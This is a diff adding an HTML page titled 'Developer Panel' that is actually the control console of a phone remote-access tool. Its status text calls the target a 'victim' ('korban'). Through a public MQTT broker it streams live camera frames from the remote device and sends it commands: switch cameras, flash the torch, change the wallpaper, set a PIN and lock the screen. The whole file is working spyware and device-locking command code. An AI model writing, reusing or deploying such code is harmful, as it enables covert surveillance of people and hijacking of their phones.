@@ -1,0 +1,294 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no" />
+<title>Developer Panel</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  :root{
+    --glass:rgba(255,255,255,.07);
+    --glass-line:rgba(255,255,255,.18);
+    --sheen:rgba(255,255,255,.35);
+    --txt:#eef3f8;
+    --dim:#9fb0c4;
+    --accent:#6fd3ff;
+    --accent2:#a78bfa;
+    --danger:#ff6b81;
+  }
+  html,body{min-height:100%;}
+  body{
+    background:#070b12;
+    color:var(--txt);
+    font-family:-apple-system,BlinkMacSystemFont,"SF Pro Display","Segoe UI",Roboto,sans-serif;
+    padding:18px 16px 46px;
+    position:relative;
+    overflow-x:hidden;
+  }
+
+  /* ---------- liquid blobs ---------- */
+  .blob{position:fixed;border-radius:50%;filter:blur(80px);opacity:.55;z-index:0;
+    pointer-events:none;animation:drift 18s ease-in-out infinite alternate}
+  .b1{width:420px;height:420px;left:-140px;top:-120px;
+    background:radial-gradient(circle at 30% 30%,#2a6bff,#7b3dff 60%,transparent 75%)}
+  .b2{width:460px;height:460px;right:-180px;top:20%;
+    background:radial-gradient(circle at 60% 40%,#00e5ff,#00ff9d 55%,transparent 75%);
+    animation-duration:22s;animation-direction:alternate-reverse}
+  .b3{width:380px;height:380px;left:20%;bottom:-160px;
+    background:radial-gradient(circle at 50% 50%,#ff3d8b,#ff8a3d 55%,transparent 75%);
+    animation-duration:26s}
+  @keyframes drift{
+    0%{transform:translate(0,0) scale(1)}
+    50%{transform:translate(40px,30px) scale(1.08)}
+    100%{transform:translate(-30px,50px) scale(.96)}
+  }
+
+  .wrap{position:relative;z-index:2;max-width:720px;margin:0 auto}
+
+  h1{
+    font-size:19px;font-weight:700;letter-spacing:.02em;margin-bottom:16px;
+    background:linear-gradient(90deg,#fff,#9fd8ff 45%,#c9b6ff);
+    -webkit-background-clip:text;background-clip:text;color:transparent;
+    display:flex;align-items:center;gap:10px;
+  }
+  h1 .dot{width:10px;height:10px;border-radius:50%;background:#00ffb0;
+    box-shadow:0 0 12px #00ffb0;animation:pulse 1.6s infinite}
+  @keyframes pulse{0%,100%{opacity:1}50%{opacity:.35}}
+
+  /* ---------- glass box ---------- */
+  .box{
+    position:relative;
+    border-radius:22px;
+    padding:16px;
+    margin-bottom:14px;
+    background:linear-gradient(160deg,rgba(255,255,255,.10),rgba(255,255,255,.03));
+    border:1px solid var(--glass-line);
+    backdrop-filter:blur(24px) saturate(160%);
+    -webkit-backdrop-filter:blur(24px) saturate(160%);
+    box-shadow:
+      inset 0 1px 0 rgba(255,255,255,.28),
+      inset 0 -1px 0 rgba(255,255,255,.06),
+      0 18px 40px rgba(0,0,0,.35);
+    overflow:hidden;
+  }
+  /* top sheen */
+  .box::before{
+    content:"";position:absolute;left:0;right:0;top:0;height:1px;
+    background:linear-gradient(90deg,transparent,rgba(255,255,255,.6),transparent);
+    opacity:.7;
+  }
+  /* soft inner glow blob */
+  .box::after{
+    content:"";position:absolute;width:220px;height:220px;border-radius:50%;
+    right:-80px;top:-100px;background:radial-gradient(circle,rgba(255,255,255,.14),transparent 70%);
+    pointer-events:none;
+  }
+
+  .box-head{
+    display:flex;align-items:center;gap:11px;margin-bottom:14px;
+    font-size:13px;font-weight:600;letter-spacing:.04em;color:#eaf3ff;
+  }
+  .ico{
+    width:38px;height:38px;border-radius:50%;display:flex;align-items:center;justify-content:center;
+    background:linear-gradient(145deg,rgba(255,255,255,.22),rgba(255,255,255,.05));
+    border:1px solid rgba(255,255,255,.22);
+    box-shadow:inset 0 1px 0 rgba(255,255,255,.45),0 4px 14px rgba(0,0,0,.3);
+    flex-shrink:0;
+  }
+  .ico svg{width:18px;height:18px;stroke:#bfe8ff;fill:none;stroke-width:1.8;
+    stroke-linecap:round;stroke-linejoin:round;
+    filter:drop-shadow(0 0 6px rgba(110,210,255,.6))}
+
+  .row{display:flex;flex-wrap:wrap;gap:9px;align-items:center}
+
+  button{
+    font:inherit;font-size:13px;font-weight:600;cursor:pointer;
+    padding:10px 15px;border-radius:999px;
+    color:#eaf3ff;
+    background:linear-gradient(160deg,rgba(255,255,255,.16),rgba(255,255,255,.05));
+    border:1px solid rgba(255,255,255,.25);
+    backdrop-filter:blur(10px);
+    box-shadow:inset 0 1px 0 rgba(255,255,255,.4),0 6px 16px rgba(0,0,0,.25);
+    transition:transform .12s,box-shadow .2s,background .2s;
+  }
+  button:hover{background:linear-gradient(160deg,rgba(255,255,255,.24),rgba(255,255,255,.08));
+    box-shadow:inset 0 1px 0 rgba(255,255,255,.5),0 8px 22px rgba(0,0,0,.3),0 0 18px rgba(110,210,255,.35)}
+  button:active{transform:translateY(1px) scale(.99)}
+
+  button.primary{
+    background:linear-gradient(160deg,rgba(110,210,255,.55),rgba(110,210,255,.2));
+    border-color:rgba(150,225,255,.6);
+    color:#03121c;
+    box-shadow:inset 0 1px 0 rgba(255,255,255,.7),0 8px 24px rgba(80,190,255,.35);
+  }
+  button.danger{
+    background:linear-gradient(160deg,rgba(255,107,129,.5),rgba(255,107,129,.18));
+    border-color:rgba(255,150,165,.55);
+    color:#2a0509;
+    box-shadow:inset 0 1px 0 rgba(255,255,255,.5),0 8px 24px rgba(255,90,110,.3);
+  }
+
+  input{
+    font:inherit;font-size:13px;color:#eaf3ff;
+    padding:10px 13px;border-radius:999px;
+    background:rgba(255,255,255,.06);
+    border:1px solid rgba(255,255,255,.2);
+    box-shadow:inset 0 2px 6px rgba(0,0,0,.3);
+    outline:none;width:110px;
+    transition:border-color .2s,box-shadow .2s;
+  }
+  input:focus{border-color:rgba(150,225,255,.8);
+    box-shadow:inset 0 2px 6px rgba(0,0,0,.3),0 0 0 3px rgba(110,210,255,.2)}
+  input.wide{flex:1;min-width:170px;width:auto}
+
+  img{width:100%;max-width:520px;border-radius:18px;background:#000;
+    border:1px solid rgba(255,255,255,.18);min-height:200px;display:block;
+    box-shadow:0 14px 34px rgba(0,0,0,.4)}
+
+  .status{font-size:12px;color:var(--dim);margin-top:10px;letter-spacing:.02em}
+</style>
+</head>
+<body>
+<div class="blob b1"></div>
+<div class="blob b2"></div>
+<div class="blob b3"></div>
+
+<div class="wrap">
+  <h1><span class="dot"></span> Developer Panel</h1>
+
+  <!-- KAMERA -->
+  <div class="box">
+    <div class="box-head">
+      <span class="ico"><svg viewBox="0 0 24 24"><path d="M3 8h3l2-3h8l2 3h3v11H3z"/><circle cx="12" cy="13" r="3.5"/></svg></span>
+      Kamera
+    </div>
+    <div class="row">
+      <button class="primary" id="frontBtn">Kamera Depan</button>
+      <button class="primary" id="backBtn">Kamera Belakang</button>
+    </div>
+  </div>
+
+  <!-- SENTER -->
+  <div class="box">
+    <div class="box-head">
+      <span class="ico"><svg viewBox="0 0 24 24"><path d="M6 3h12l-3 6v12H9V9z"/><path d="M9 9h6"/><path d="M12 3v6"/></svg></span>
+      Senter
+    </div>
+    <div class="row">
+      <button id="torchOn">Senter ON</button>
+      <button id="torchOff">Senter OFF</button>
+      <input id="blinkMs" type="number" value="200" min="40" step="20" />
+      <button id="blinkStart">Kedip Mulai</button>
+      <button id="blinkStop">Kedip Stop</button>
+    </div>
+  </div>
+
+  <!-- WALLPAPER -->
+  <div class="box">
+    <div class="box-head">
+      <span class="ico"><svg viewBox="0 0 24 24"><rect x="3" y="4" width="18" height="16" rx="2"/><circle cx="9" cy="10" r="1.5"/><path d="M21 16l-5-5-6 6-3-3-4 4"/></svg></span>
+      Wallpaper
+    </div>
+    <div class="row">
+      <input id="wallUrl" class="wide" placeholder="https://... gambar wallpaper" />
+      <button id="wallSet">Set Wallpaper</button>
+      <button id="wallReset">Reset</button>
+    </div>
+  </div>
+
+  <!-- LOCK SCREEN -->
+  <div class="box">
+    <div class="box-head">
+      <span class="ico"><svg viewBox="0 0 24 24"><rect x="5" y="11" width="14" height="9" rx="2"/><path d="M8 11V8a4 4 0 018 0v3"/><circle cx="12" cy="15.5" r="1.2"/></svg></span>
+      Lock Screen
+    </div>
+    <div class="row">
+      <input id="pinInput" type="tel" inputmode="numeric" maxlength="6" value="1234" placeholder="PIN" />
+      <button id="pinSet">Set PIN</button>
+      <button class="danger" id="lockOn">Lock ON</button>
+      <button id="lockOff">Lock OFF</button>
+    </div>
+  </div>
+
+  <!-- LIVE VIEW -->
+  <div class="box">
+    <div class="box-head">
+      <span class="ico"><svg viewBox="0 0 24 24"><rect x="2" y="5" width="15" height="14" rx="2"/><path d="M17 10l5-3v10l-5-3z"/></svg></span>
+      Live View
+    </div>
+    <img id="view" alt="" />
+    <div class="status" id="status">Menunggu korban…</div>
+  </div>
+</div>
+
+<script src="https://unpkg.com/mqtt/dist/mqtt.min.js"></script>
+<script>
+(() => {
+  "use strict";
+
+  const BROKER      = "wss://broker.emqx.io:8084/mqtt";
+  const TOPIC_FRAME = "pannrat/2f9c/frame";
+  const TOPIC_CMD   = "pannrat/2f9c/cmd";
+
+  const view   = document.getElementById("view");
+  const status = document.getElementById("status");
+
+  let client = mqtt.connect(BROKER, { reconnectPeriod: 2000 });
+
+  client.on("connect", () => {
+    status.textContent = "Terhubung. Menunggu korban…";
+    client.subscribe(TOPIC_FRAME);
+  });
+
+  client.on("message", (topic, msg) => {
+    if (topic !== TOPIC_FRAME) return;
+    view.src = "data:image/jpeg;base64," + msg.toString();
+    status.textContent = "Stream aktif.";
+  });
+
+  client.on("close", () => { status.textContent = "Koneksi terputus, mencoba ulang…"; });
+
+  function send(obj) {
+    if (client && client.connected) client.publish(TOPIC_CMD, JSON.stringify(obj));
+  }
+
+  document.getElementById("frontBtn").addEventListener("click", () => send({ type: "cam", side: "front" }));
+  document.getElementById("backBtn").addEventListener("click",  () => send({ type: "cam", side: "back" }));
+
+  document.getElementById("torchOn").addEventListener("click",  () => send({ type: "torch", on: true }));
+  document.getElementById("torchOff").addEventListener("click", () => send({ type: "torch", on: false }));
+  document.getElementById("blinkStart").addEventListener("click", () => {
+    send({ type: "blink", on: true, ms: parseInt(document.getElementById("blinkMs").value) || 200 });
+  });
+  document.getElementById("blinkStop").addEventListener("click", () => send({ type: "blink", on: false }));
+
+  document.getElementById("wallSet").addEventListener("click", () => {
+    const url = document.getElementById("wallUrl").value.trim();
+    if (!url) { status.textContent = "URL wallpaper kosong."; return; }
+    send({ type: "wallpaper", url });
+    status.textContent = "Perintah wallpaper dikirim.";
+  });
+  document.getElementById("wallReset").addEventListener("click", () => {
+    send({ type: "wallpaper", url: "" });
+    status.textContent = "Wallpaper direset.";
+  });
+
+  document.getElementById("pinSet").addEventListener("click", () => {
+    const pin = document.getElementById("pinInput").value.trim() || "1234";
+    send({ type: "setpin", pin });
+    status.textContent = "PIN diset ke " + pin;
+  });
+  document.getElementById("lockOn").addEventListener("click", () => {
+    const pin = document.getElementById("pinInput").value.trim() || "1234";
+    send({ type: "setpin", pin });
+    send({ type: "lock", on: true });
+    status.textContent = "Lock ON dikirim.";
+  });
+  document.getElementById("lockOff").addEventListener("click", () => {
+    send({ type: "lock", on: false });
+    status.textContent = "Lock OFF dikirim.";
+  });
+})();
+</script>
+</body>
+</html>
